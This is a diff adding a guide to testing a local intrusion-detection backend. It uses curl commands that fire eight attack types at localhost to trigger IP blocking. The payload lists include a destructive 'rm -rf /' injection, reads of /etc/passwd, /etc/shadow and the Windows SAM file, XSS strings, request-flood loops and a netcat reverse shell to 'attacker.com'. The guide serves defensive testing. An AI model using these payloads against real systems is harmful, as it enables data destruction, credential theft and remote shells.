@@ -1,0 +1,506 @@
+================================================================================
+            HOW TO EXECUTE ALL 8 ATTACKS - STEP-BY-STEP GUIDE
+================================================================================
+
+BEFORE YOU START:
+✓ Backend must be running: python app.py (in WEB 1/backend)
+✓ Server should be at: http://localhost:5000
+✓ Check backend is up: http://localhost:5000/check-health
+✓ Keep DEVELOPMENT_MODE=True (default) so localhost is NOT blocked
+✓ All commands use curl command-line tool
+✓ Choose either PowerShell (Windows) or Bash (Linux/Mac)
+
+================================================================================
+                         ATTACK #1: SQL INJECTION
+================================================================================
+
+WHAT IS IT?
+  Attacker tries to inject SQL code into login fields to bypass authentication
+  Example: Instead of normal email, use: admin' OR '1'='1
+  This tries to make the query always return true
+
+HOW TO EXECUTE (PowerShell - Windows):
+  
+  curl -X POST "http://localhost:5000/login" \
+    -H "Content-Type: application/json" \
+    -d '{"email":"admin'\'' OR '\''1'\''='\''1","password":"test"}'
+
+HOW TO EXECUTE (Bash - Linux/Mac):
+  
+  curl -X POST "http://localhost:5000/login" \
+    -H "Content-Type: application/json" \
+    -d '{"email":"admin'"'"' OR '"'"'1'"'"'='"'"'1","password":"test"}'
+
+SIMPLE CURL COMMAND (both OS):
+  
+  curl -X POST http://localhost:5000/login -H "Content-Type: application/json" \
+    -d {"email":"admin' OR '1'='1","password":"test"}
+
+EXPECTED RESULT:
+  ✓ Check /blocked page - your IP should be blocked
+  ✓ Attack should show in logs
+  ✓ Reason: SQL Injection detected
+
+================================================================================
+                            ATTACK #2: CSRF
+================================================================================
+
+WHAT IS IT?
+  Cross-Site Request Forgery - attacker tricks browser into making unwanted requests
+  Detection: checks User-Agent, Origin header, Content-Type
+
+HOW TO EXECUTE (PowerShell - Windows):
+  
+  curl -X POST "http://localhost:5000/login" `
+    -H "Content-Type: application/x-www-form-urlencoded" `
+    -H "User-Agent: python-requests" `
+    -d "email=test@test.com&password=test"
+
+HOW TO EXECUTE (Bash - Linux/Mac):
+  
+  curl -X POST "http://localhost:5000/login" \
+    -H "Content-Type: application/x-www-form-urlencoded" \
+    -H "User-Agent: python-requests" \
+    -d "email=test@test.com&password=test"
+
+KEY POINTS:
+  • "User-Agent: python-requests" is suspicious (real browsers use different UA)
+  • "Content-Type: form-urlencoded" without Origin header = CSRF
+  • Backend detects bot-like patterns
+
+EXPECTED RESULT:
+  ✓ Your IP gets blocked as CSRF attacker
+  ✓ Shows in /blocked list with reason: CSRF detected
+  ✓ Block duration: 1 hour (3600 seconds)
+
+================================================================================
+                         ATTACK #3: BRUTE FORCE
+================================================================================
+
+WHAT IS IT?
+  Attacker tries login many times with wrong password to guess credentials
+  Detection: 5+ failed attempts from same IP in 15 minutes = block
+
+HOW TO EXECUTE (PowerShell - Windows):
+  
+  $url = "http://localhost:5000/login"
+  for ($i=1; $i -le 6; $i++) {
+    curl -X POST $url `
+      -H "Content-Type: application/json" `
+      -d '{"email":"test@test.com","password":"wrongpassword"}'
+    Start-Sleep -Milliseconds 300
+  }
+
+HOW TO EXECUTE (Bash - Linux/Mac):
+  
+  for i in {1..6}; do
+    curl -X POST "http://localhost:5000/login" \
+      -H "Content-Type: application/json" \
+      -d '{"email":"test@test.com","password":"wrongpassword"}'
+    sleep 0.3
+  done
+
+SIMPLE VERSION (just run 6 times manually):
+  
+  curl -X POST http://localhost:5000/login \
+    -H "Content-Type: application/json" \
+    -d {"email":"test@test.com","password":"wrongpassword"}
+  
+  (repeat above command 6 times)
+
+EXPECTED RESULT:
+  ✓ After 5-6 attempts, your IP gets blocked
+  ✓ Shows reason: Brute Force detected
+  ✓ Block duration: 15 minutes (900 seconds)
+
+================================================================================
+                         ATTACK #4: XSS (CROSS-SITE SCRIPTING)
+================================================================================
+
+WHAT IS IT?
+  Injecting JavaScript code that runs in victim's browser
+  Detection: looks for <script>, <iframe>, onclick, onerror tags
+  Example: <script>alert('hacked')</script>
+
+HOW TO EXECUTE (PowerShell - Windows):
+  
+  curl -X POST "http://localhost:5000/predict" `
+    -H "Content-Type: application/json" `
+    -d '{"payload":"<script>alert(1)</script>"}'
+
+HOW TO EXECUTE (Bash - Linux/Mac):
+  
+  curl -X POST "http://localhost:5000/predict" \
+    -H "Content-Type: application/json" \
+    -d '{"payload":"<script>alert(1)</script>"}'
+
+OTHER XSS PAYLOADS TO TRY:
+  
+  • <img src=x onerror="alert('xss')">
+  • <iframe src="javascript:alert('xss')"></iframe>
+  • <svg onload="alert('xss')">
+  • "><script>alert('xss')</script>
+
+EXPECTED RESULT:
+  ✓ Your IP gets blocked
+  ✓ Reason: XSS attack detected
+  ✓ Block duration: 30 minutes (1800 seconds)
+
+================================================================================
+                      ATTACK #5: COMMAND INJECTION
+================================================================================
+
+WHAT IS IT?
+  Injecting system shell commands into input
+  Detection: looks for ; && || ` and system keywords like rm, cat, etc
+  Example: ; rm -rf / (tries to delete everything)
+
+HOW TO EXECUTE (PowerShell - Windows):
+  
+  curl -X POST "http://localhost:5000/predict" `
+    -H "Content-Type: application/json" `
+    -d '{"payload":"; rm -rf /"}'
+
+HOW TO EXECUTE (Bash - Linux/Mac):
+  
+  curl -X POST "http://localhost:5000/predict" \
+    -H "Content-Type: application/json" \
+    -d '{"payload":"; rm -rf /"}'
+
+OTHER COMMAND INJECTION PAYLOADS:
+  
+  • && cat /etc/passwd
+  • || whoami
+  • `whoami`
+  • $(whoami)
+  • ; nc attacker.com 4444 -e /bin/sh
+
+EXPECTED RESULT:
+  ✓ Your IP gets blocked
+  ✓ Reason: Command Injection detected
+  ✓ Block duration: 1 hour (3600 seconds)
+
+================================================================================
+                      ATTACK #6: DIRECTORY TRAVERSAL
+================================================================================
+
+WHAT IS IT?
+  Attacker tries to access files outside intended directory
+  Uses: ../ or ..\ to go up directory levels
+  Example: ../../etc/passwd (tries to read password file)
+
+HOW TO EXECUTE (PowerShell - Windows):
+  
+  curl -X POST "http://localhost:5000/predict" `
+    -H "Content-Type: application/json" `
+    -d '{"payload":"../../etc/passwd"}'
+
+HOW TO EXECUTE (Bash - Linux/Mac):
+  
+  curl -X POST "http://localhost:5000/predict" \
+    -H "Content-Type: application/json" \
+    -d '{"payload":"../../etc/passwd"}'
+
+OTHER DIRECTORY TRAVERSAL PAYLOADS:
+  
+  • ../../../windows/system32/config/sam
+  • ../../../../../../etc/shadow
+  • ..%2F..%2F..%2Fetc%2Fpasswd (URL encoded)
+  • ....//....//....//etc/passwd
+  • ...\..\..\..\windows\win.ini
+
+EXPECTED RESULT:
+  ✓ Your IP gets blocked
+  ✓ Reason: Directory Traversal detected
+  ✓ Block duration: 1 hour (3600 seconds)
+
+================================================================================
+                         ATTACK #7: DoS (DENIAL OF SERVICE)
+================================================================================
+
+WHAT IS IT?
+  Overwhelming server with too many requests
+  Detection: abnormal request rate from single IP
+  Goal: crash server or make it unresponsive
+
+HOW TO EXECUTE (PowerShell - Windows):
+  
+  for ($i=1; $i -le 100; $i++) {
+    curl "http://localhost:5000/logs" -o $null
+    Write-Host "Request $i"
+  }
+
+HOW TO EXECUTE (Bash - Linux/Mac):
+  
+  for i in {1..100}; do
+    curl "http://localhost:5000/logs" > /dev/null
+    echo "Request $i"
+  done
+
+AGGRESSIVE VERSION (sends 500 requests):
+  
+  PowerShell:
+    for ($i=1; $i -le 500; $i++) {
+      curl "http://localhost:5000/logs" -o $null 2>&1
+    }
+  
+  Bash:
+    for i in {1..500}; do curl -s http://localhost:5000/logs > /dev/null; done
+
+EXPECTED RESULT:
+  ✓ Your IP gets blocked after sustained requests
+  ✓ Reason: DoS/Rate Limiting detected
+  ✓ Block duration: 30 minutes (1800 seconds)
+
+================================================================================
+                      ATTACK #8: PAYMENT ANOMALY
+================================================================================
+
+WHAT IS IT?
+  Unusual payment patterns that indicate fraud
+  Detection: checks for:
+    • Abnormally high amounts
+    • Invalid card numbers
+    • Impossible geographic patterns
+    • Too many transactions too fast
+
+HOW TO EXECUTE (PowerShell - Windows):
+  
+  curl -X POST "http://localhost:5000/payment" `
+    -H "Content-Type: application/json" `
+    -d '{"amount":999999,"card":"4111111111111111"}'
+
+HOW TO EXECUTE (Bash - Linux/Mac):
+  
+  curl -X POST "http://localhost:5000/payment" \
+    -H "Content-Type: application/json" \
+    -d '{"amount":999999,"card":"4111111111111111"}'
+
+OTHER PAYMENT ANOMALY PAYLOADS:
+  
+  • {"amount":0,"card":"1234567890123456"} (zero amount)
+  • {"amount":-100,"card":"4111111111111111"} (negative amount)
+  • {"amount":50000,"card":"invalid"} (suspicious high + invalid card)
+  • {"amount":100,"card":"0000000000000000"} (test card)
+
+EXPECTED RESULT:
+  ✓ Your IP gets blocked
+  ✓ Reason: Payment Anomaly detected
+  ✓ Block duration: 1 hour (3600 seconds)
+
+================================================================================
+                    CHECKING YOUR BLOCKING STATUS
+================================================================================
+
+COMMAND TO CHECK IF YOU'RE BLOCKED:
+
+  PowerShell:
+    curl http://localhost:5000/check-ip-status
+  
+  Bash:
+    curl http://localhost:5000/check-ip-status
+
+EXPECTED RESPONSE (when blocked):
+  {"ip": "192.168.x.x", "blocked": true, "message": "Your IP is blocked..."}
+
+GET ALL BLOCKED IPs:
+
+  PowerShell:
+    curl http://localhost:5000/blocked
+  
+  Bash:
+    curl http://localhost:5000/blocked
+
+RESPONSE (list of all blocked IPs):
+  [
+    {"ip": "192.168.x.x", "reason": "SQL Injection", "blocked_until": 1234567890},
+    {"ip": "10.0.0.x", "reason": "Brute Force", "blocked_until": 1234567900},
+    ...
+  ]
+
+================================================================================
+                         UNBLOCKING YOUR IP
+================================================================================
+
+WAIT FOR AUTOMATIC UNBLOCK:
+  • Attacks automatically unblock after their block duration expires
+  • CRITICAL attacks: 1 hour (3600 seconds)
+  • MEDIUM attacks: 30 minutes (1800 seconds)
+  • LOW attacks: 15 minutes (900 seconds)
+
+MANUAL UNBLOCK (if needed):
+
+  PowerShell:
+    curl -X POST "http://localhost:5000/unblock_ip" `
+      -H "Content-Type: application/json" `
+      -d '{"ip":"YOUR_IP_HERE"}'
+  
+  Bash:
+    curl -X POST http://localhost:5000/unblock_ip \
+      -H "Content-Type: application/json" \
+      -d '{"ip":"YOUR_IP_HERE"}'
+
+FIND YOUR IP:
+  PowerShell:
+    curl http://localhost:5000/check-ip-status | Select-String '"ip"'
+  
+  Bash:
+    curl http://localhost:5000/check-ip-status | grep '"ip"'
+
+================================================================================
+                        COMPLETE ATTACK SEQUENCE
+================================================================================
+
+Run all 8 attacks one after another (PowerShell):
+
+  $base = "http://localhost:5000"
+  
+  Write-Host "1. SQL Injection..."
+  curl -X POST "$base/login" -H "Content-Type: application/json" -d '{"email":"admin'\'' OR '\''1'\''='\''1","password":"test"}'
+  Start-Sleep -Seconds 1
+  
+  Write-Host "`n2. CSRF..."
+  curl -X POST "$base/login" -H "Content-Type: application/x-www-form-urlencoded" -H "User-Agent: python-requests" -d "email=test@test.com&password=test"
+  Start-Sleep -Seconds 1
+  
+  Write-Host "`n3. Brute Force (6 attempts)..."
+  for ($i=1; $i -le 6; $i++) {
+    curl -X POST "$base/login" -H "Content-Type: application/json" -d '{"email":"test@test.com","password":"wrongpassword"}'
+    Start-Sleep -Milliseconds 300
+  }
+  Start-Sleep -Seconds 1
+  
+  Write-Host "`n4. XSS..."
+  curl -X POST "$base/predict" -H "Content-Type: application/json" -d '{"payload":"<script>alert(1)</script>"}'
+  Start-Sleep -Seconds 1
+  
+  Write-Host "`n5. Command Injection..."
+  curl -X POST "$base/predict" -H "Content-Type: application/json" -d '{"payload":"; rm -rf /"}'
+  Start-Sleep -Seconds 1
+  
+  Write-Host "`n6. Directory Traversal..."
+  curl -X POST "$base/predict" -H "Content-Type: application/json" -d '{"payload":"../../etc/passwd"}'
+  Start-Sleep -Seconds 1
+  
+  Write-Host "`n7. DoS (100 requests)..."
+  for ($i=1; $i -le 100; $i++) {
+    curl "$base/logs" -o $null
+  }
+  Start-Sleep -Seconds 1
+  
+  Write-Host "`n8. Payment Anomaly..."
+  curl -X POST "$base/payment" -H "Content-Type: application/json" -d '{"amount":999999,"card":"4111111111111111"}'
+  
+  Write-Host "`n`nAll attacks sent! Check: curl http://localhost:5000/blocked"
+
+Run all 8 attacks one after another (Bash):
+
+  #!/bin/bash
+  BASE="http://localhost:5000"
+  
+  echo "1. SQL Injection..."
+  curl -s -X POST "$BASE/login" -H "Content-Type: application/json" -d '{"email":"admin'"'"' OR '"'"'1'"'"'='"'"'1","password":"test"}'
+  sleep 1
+  
+  echo -e "\n2. CSRF..."
+  curl -s -X POST "$BASE/login" -H "Content-Type: application/x-www-form-urlencoded" -H "User-Agent: python-requests" -d "email=test@test.com&password=test"
+  sleep 1
+  
+  echo -e "\n3. Brute Force (6 attempts)..."
+  for i in {1..6}; do
+    curl -s -X POST "$BASE/login" -H "Content-Type: application/json" -d '{"email":"test@test.com","password":"wrongpassword"}'
+    sleep 0.3
+  done
+  sleep 1
+  
+  echo -e "\n4. XSS..."
+  curl -s -X POST "$BASE/predict" -H "Content-Type: application/json" -d '{"payload":"<script>alert(1)</script>"}'
+  sleep 1
+  
+  echo -e "\n5. Command Injection..."
+  curl -s -X POST "$BASE/predict" -H "Content-Type: application/json" -d '{"payload":"; rm -rf /"}'
+  sleep 1
+  
+  echo -e "\n6. Directory Traversal..."
+  curl -s -X POST "$BASE/predict" -H "Content-Type: application/json" -d '{"payload":"../../etc/passwd"}'
+  sleep 1
+  
+  echo -e "\n7. DoS (100 requests)..."
+  for i in {1..100}; do
+    curl -s "$BASE/logs" > /dev/null
+  done
+  sleep 1
+  
+  echo -e "\n8. Payment Anomaly..."
+  curl -s -X POST "$BASE/payment" -H "Content-Type: application/json" -d '{"amount":999999,"card":"4111111111111111"}'
+  
+  echo -e "\n\nAll attacks sent! Check: curl http://localhost:5000/blocked"
+
+================================================================================
+                        TROUBLESHOOTING
+================================================================================
+
+PROBLEM: "Connection refused"
+SOLUTION:
+  ✓ Make sure backend is running: python app.py
+  ✓ Check you're in: WEB 1/backend directory
+  ✓ Server should start at: http://localhost:5000
+  ✓ Verify with: curl http://localhost:5000/check-health
+
+PROBLEM: Commands not working on Windows
+SOLUTION:
+  ✓ Use PowerShell (not Command Prompt)
+  ✓ Install curl: winget install curl
+  ✓ Use backticks ` for line breaks in PowerShell
+  ✓ Use quotes ' and " correctly
+
+PROBLEM: "curl: command not found"
+SOLUTION:
+  ✓ Windows: Install curl with: winget install curl
+  ✓ Mac: Already installed or: brew install curl
+  ✓ Linux: sudo apt install curl (Ubuntu) or yum install curl (RedHat)
+
+PROBLEM: Attack didn't block my IP
+SOLUTION:
+  ✓ Check DEVELOPMENT_MODE=True in app.py (localhost is exempt in dev mode)
+  ✓ Verify localhost is resolving to 127.0.0.1
+  ✓ Check server wasn't restarted (clears blocks)
+  ✓ Try another attack type
+
+PROBLEM: Can't unblock my IP
+SOLUTION:
+  ✓ Wait for auto-unblock (check /blocked page for timer)
+  ✓ Restart backend server (clears all blocks)
+  ✓ Call /unblock_ip endpoint with your IP
+  ✓ Change your IP (if possible)
+
+================================================================================
+                           QUICK REFERENCE
+================================================================================
+
+TYPE              ENDPOINT        METHOD  SEVERITY   BLOCK DURATION
+─────────────────────────────────────────────────────────────────
+SQL Injection     /login          POST    CRITICAL   1 hour
+CSRF              /login          POST    CRITICAL   1 hour
+Brute Force       /login          POST    LOW        15 min
+XSS               /predict        POST    MEDIUM     30 min
+Command Inj.      /predict        POST    CRITICAL   1 hour
+Dir Traversal     /predict        POST    CRITICAL   1 hour
+DoS               /logs           GET     MEDIUM     30 min
+Payment Anomaly   /payment        POST    CRITICAL   1 hour
+
+================================================================================
+                            CONTACT & HELP
+================================================================================
+
+Need help? Check these files:
+  • ATTACKS_QUICK_REFERENCE.txt - Technical details
+  • ATTACKS_README.txt - Full documentation
+  • Backend: WEB 1/backend/app.py - Source code
+  • Dashboard: Threat_attack/src/ - Frontend code
+
+API Status Check: http://localhost:5000/check-health
+View Blocked IPs: http://localhost:5000/blocked
+Check Your IP: http://localhost:5000/check-ip-status
+
+================================================================================
